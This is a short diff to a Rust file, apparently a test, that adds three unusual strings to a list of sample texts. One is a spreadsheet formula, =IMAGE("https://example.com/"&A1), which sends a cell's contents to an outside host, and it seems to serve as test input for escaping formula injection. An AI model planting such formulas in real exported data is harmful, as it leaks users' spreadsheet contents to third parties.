@@ -124,7 +124,7 @@ const ODD: [&str; 16] = [
     "a\nb\tc",
 ];
 
-const TEXTS: [&str; 14] = [
+const TEXTS: [&str; 17] = [
     "",
     "4711",
     "See you at 5",
@@ -139,6 +139,9 @@ const TEXTS: [&str; 14] = [
     "\u{0}",
     "\u{1f600}",
     "data: a word and a colon",
+    "=IMAGE(\"https://example.com/\"&A1)",
+    "=\"\"\"",
+    "@\u{e9}('",
 ];
 
 const AROUND: [&str; 12] = [
